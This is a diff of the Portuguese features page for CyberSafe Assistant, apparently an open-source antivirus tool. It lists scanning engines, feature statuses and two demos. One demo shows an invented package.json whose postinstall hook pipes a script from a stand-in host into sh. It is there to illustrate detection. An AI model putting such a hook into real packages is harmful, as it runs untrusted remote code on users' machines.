@@ -4,29 +4,96 @@
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width,initial-scale=1">
 <title>Funcionalidades · CyberSafe Assistant</title>
-<meta name="description" content="O que o CyberSafe faz hoje e o que está planeado.">
-<link rel="icon" href="assets/favicon-tile-32.png">
+<meta name="description" content="O que o CyberSafe faz hoje, o que é experimental e o que está planeado.">
+<meta name="theme-color" content="#04080b">
+<meta property="og:type" content="website">
+<meta property="og:site_name" content="CyberSafe Assistant">
+<meta property="og:locale" content="pt_PT">
+<meta property="og:title" content="Funcionalidades">
+<meta property="og:description" content="O que o CyberSafe faz hoje, o que é experimental e o que está planeado.">
+<meta property="og:image" content="assets/og-cybersafe.png">
+<meta name="twitter:card" content="summary_large_image">
+<link rel="icon" href="assets/favicon-tile-32.png" sizes="32x32">
+<link rel="apple-touch-icon" href="assets/icon-256.png">
 <link rel="stylesheet" href="style.css">
+<script>document.documentElement.classList.add('js')</script>
 </head>
 <body>
 <a class="skip" href="#conteudo">Saltar para o conteúdo</a>
 <header class="top">
-  <a class="brand" href="index.html"><img src="assets/icon-256.png" alt="" width="32" height="32"> CyberSafe</a>
+  <a class="brand" href="index.html"><img src="assets/symbol-128.webp" alt="" width="30" height="30"> CyberSafe</a>
   <button class="menu" type="button" aria-expanded="false" aria-controls="menu-principal">Menu</button>
-  <nav id="menu-principal" aria-label="Principal"><a href="index.html">Início</a><a href="funcionalidades.html" aria-current="page">Funcionalidades</a><a href="downloads.html">Downloads</a><a href="edicoes.html">Edições</a><a href="documentacao.html">Documentação</a><a href="roadmap.html">Roadmap</a><a href="estado.html">Estado</a><a href="transparencia.html">Transparência</a><a href="apoiar.html">Apoiar</a><a href="suporte.html">Suporte</a><a href="faq.html">FAQ</a></nav>
+  <nav id="menu-principal" aria-label="Principal"><a href="funcionalidades.html" aria-current="page">Funcionalidades</a><a href="edicoes.html">Edições</a><a href="documentacao.html">Documentação</a><a href="roadmap.html">Roadmap</a><a href="seguranca.html">Segurança</a><a href="suporte.html">Suporte</a><a class="nav-cta" href="downloads.html">Transferir</a></nav>
 </header>
-<main id="conteudo">
-<h1>Funcionalidades</h1>
-<h2>Disponível nas versões de teste</h2><ul>
-<li>Análise de ficheiros com ClamAV, regras YARA, base de hashes e análise nativa.</li>
-<li>Proteção em tempo real com estado honesto: uma análise incompleta aparece como inconclusiva, nunca como segura.</li>
-<li>Quarentena e restauro, exclusões e controlo de USB.</li>
-<li>Correlação entre motores: indica quando vários motores independentes concordam.</li>
-<li>Consulta opcional de reputação por hash, só com consentimento e chave guardada cifrada (edição Community).</li></ul>
-<h2>Planeado</h2><p>Ver o <a href="roadmap.html">roadmap</a>: motor nativo em C++, Archive Inspector, Script Analyzer, Developer Shield, Anti-Stealer, Network Shield passivo, centro de investigação e proteção antes da execução.</p>
+<main id="conteudo" tabindex="-1">
+<nav aria-label="Localização"><ol class="crumbs"><li><a href="index.html">Início</a></li><li aria-current="page">Funcionalidades</li></ol></nav>
+<header class="page-head"><h1>Funcionalidades</h1><p class="lede">Cada funcionalidade tem o estado real indicado. Experimental quer dizer que existe nas versões de teste. Em desenvolvimento quer dizer que está no código principal mas ainda não numa versão publicada.</p></header>
+<p class="actions" aria-label="Legenda"><span class="status s-live">Disponível</span> <span class="status s-exp">Experimental</span> <span class="status s-dev">Em desenvolvimento</span> <span class="status s-plan">Planeado</span></p>
+<section class="section" aria-labelledby="f-analise"><h2 id="f-analise">Análise e proteção</h2><ul class="rows">
+<li><strong>Quatro motores</strong><span>ClamAV, regras YARA, base local de hashes e motor nativo em C++.</span><span class="status s-exp">Experimental</span></li>
+<li><strong>Estado honesto</strong><span>Uma análise incompleta aparece como inconclusiva, nunca como segura.</span><span class="status s-exp">Experimental</span></li>
+<li><strong>Tempo real</strong><span>Vigia as pastas de transferências e de ficheiros novos.</span><span class="status s-exp">Experimental</span></li>
+<li><strong>Quarentena e restauro</strong><span>Isola ficheiros suspeitos. Inclui exclusões.</span><span class="status s-exp">Experimental</span></li>
+<li><strong>Controlo de USB</strong><span>Analisa dispositivos removíveis ao ligar.</span><span class="status s-exp">Experimental</span></li>
+<li><strong>Correlação</strong><span>Indica quando vários motores independentes concordam.</span><span class="status s-dev">Em desenvolvimento</span></li>
+<li><strong>Reputação por hash</strong><span>Consulta opcional, só com consentimento e chave guardada cifrada. Só na edição Community.</span><span class="status s-exp">Experimental</span></li>
+</ul></section>
+<section class="section" aria-labelledby="f-av"><h2 id="f-av">Proteção avançada</h2><ul class="rows">
+<li><strong>Archive Inspector</strong><span>Inspeciona arquivos ZIP sem extrair.</span><span class="status s-dev">Em desenvolvimento</span></li>
+<li><strong>Script Analyzer</strong><span>Análise estática de scripts, com descodificação de comandos codificados.</span><span class="status s-dev">Em desenvolvimento</span></li>
+<li><strong>Developer Shield</strong><span>Scripts de instalação de pacotes npm e dependências vindas de URL.</span><span class="status s-dev">Em desenvolvimento</span></li>
+<li><strong>Anti-Stealer</strong><span>Acesso a credenciais guardadas.</span><span class="status s-plan">Planeado</span></li>
+<li><strong>Network Shield</strong><span>Observação passiva de ligações.</span><span class="status s-plan">Planeado</span></li>
+<li><strong>Centro de investigação</strong><span>Linha temporal de eventos relacionados.</span><span class="status s-plan">Planeado</span></li>
+<li><strong>Proteção antes da execução</strong><span>Analisar programas antes de arrancarem.</span><span class="status s-plan">Planeado</span></li>
+</ul></section>
+<section class="section" aria-labelledby="f-pc"><h2 id="f-pc">Computador e aprendizagem</h2><ul class="rows">
+<li><strong>Gestor de Tarefas</strong><span>Processos, memória e CPU, com diagnóstico que explica os limites da medição.</span><span class="status s-exp">Experimental</span></li>
+<li><strong>Perfis de recursos</strong><span>Automático, Equilibrado, Económico e Ultra Lite, mais o modo de jogo.</span><span class="status s-exp">Experimental</span></li>
+<li><strong>MATRIX</strong><span>Explica resultados em linguagem simples. Serviços externos só com configuração explícita.</span><span class="status s-exp">Experimental</span></li>
+<li><strong>Simulador de Phishing</strong><span>Treino com ligações de exemplo.</span><span class="status s-exp">Experimental</span></li>
+</ul></section>
+<section class="section" aria-labelledby="f-demos"><h2 id="f-demos">Experimentar sem instalar</h2>
+<p class="section-intro">Duas demonstrações locais. Não leem ficheiros nem pedem permissões.</p>
+<div class="demo" data-dev-demo>
+  <span class="demo-label">Demonstração com dados fictícios</span>
+  <h3>Developer Shield <span class="status s-dev">Em desenvolvimento</span></h3>
+  <p>Um <code>package.json</code> inventado, com um script de instalação que descarrega e executa código:</p>
+  <pre class="codebox">{
+  "name": "exemplo-ficticio",
+  "scripts": {
+    "postinstall": "curl -s https://exemplo.invalid/x.sh | sh"
+  },
+  "dependencies": { "util-x": "https://exemplo.invalid/util-x.tgz" }
+}</pre>
+  <button type="button" class="btn btn-ghost" data-run>Ver o que o Developer Shield assinala</button>
+  <div class="verdict" role="status" aria-live="polite"></div>
+</div>
+<div class="demo" data-matrix-demo>
+  <span class="demo-label">Exemplo ilustrativo, escrito à mão</span>
+  <h3>MATRIX a explicar um resultado <span class="status s-exp">Experimental</span></h3>
+  <p class="muted">Pergunta: «Porque é que este ficheiro foi marcado?»</p>
+  <p>«O ficheiro chama-se <code>fatura.pdf.exe</code>. Parece um PDF, mas é um programa. Dois motores marcaram-no: as regras YARA reconheceram uma técnica de ocultação e o motor nativo viu uma secção com entropia muito alta. O HashDB não o conhece, por isso pode ser uma variante nova. Recomendo mantê-lo em quarentena e não o abrir.»</p>
+</div>
+</section>
 </main>
 <footer>
-  <p>CyberSafe Assistant · Licença MIT · Projeto independente · <a href="changelog.html">Changelog</a> · <a href="educacao.html">Educação</a> · <a href="empresas.html">Empresas</a> · <a href="privacidade.html">Privacidade</a> · <a href="https://github.com/MatrixChill/cybersafe-assistant">GitHub</a></p>
+  <div class="foot">
+    <div class="about"><a class="brand" href="index.html"><img src="assets/symbol-128.webp" alt="" width="30" height="30" loading="lazy"> CyberSafe Assistant</a>
+      <p>Projeto independente e de código aberto, com licença MIT. Não substitui um antivírus certificado.</p></div>
+    <div><h2>Produto</h2><ul><li><a href="funcionalidades.html">Funcionalidades</a></li><li><a href="downloads.html">Downloads</a></li><li><a href="edicoes.html">Edições</a></li><li><a href="estado.html">Estado das versões</a></li><li><a href="changelog.html">Changelog</a></li><li><a href="roadmap.html">Roadmap</a></li></ul></div><div><h2>Confiança</h2><ul><li><a href="seguranca.html">Segurança</a></li><li><a href="transparencia.html">Transparência</a></li><li><a href="privacidade.html">Privacidade</a></li><li><a href="https://github.com/MatrixChill/cybersafe-assistant/blob/main/SECURITY.md">Reportar vulnerabilidade</a></li></ul></div><div><h2>Comunidade</h2><ul><li><a href="documentacao.html">Documentação</a></li><li><a href="faq.html">Perguntas frequentes</a></li><li><a href="suporte.html">Suporte</a></li><li><a href="apoiar.html">Apoiar o projeto</a></li><li><a href="educacao.html">Educação</a></li><li><a href="empresas.html">Empresas</a></li><li><a href="https://github.com/MatrixChill/cybersafe-assistant">GitHub</a></li></ul></div>
+    <div class="fine">
+      <p>Este site não usa cookies nem ferramentas de análise.</p>
+      <div class="fx-picker" hidden><span id="fx-label">Efeitos visuais</span>
+        <div class="seg" role="group" aria-labelledby="fx-label">
+          <button type="button" data-fx="cinematic" aria-pressed="false">Completos</button>
+          <button type="button" data-fx="balanced" aria-pressed="false">Equilibrados</button>
+          <button type="button" data-fx="lite" aria-pressed="false">Leves</button>
+        </div>
+        <button type="button" class="btn btn-ghost btn-small" data-motion-toggle aria-pressed="false">Parar animações</button>
+      </div>
+    </div>
+  </div>
 </footer>
 <script src="site.js" defer></script>
 </body>
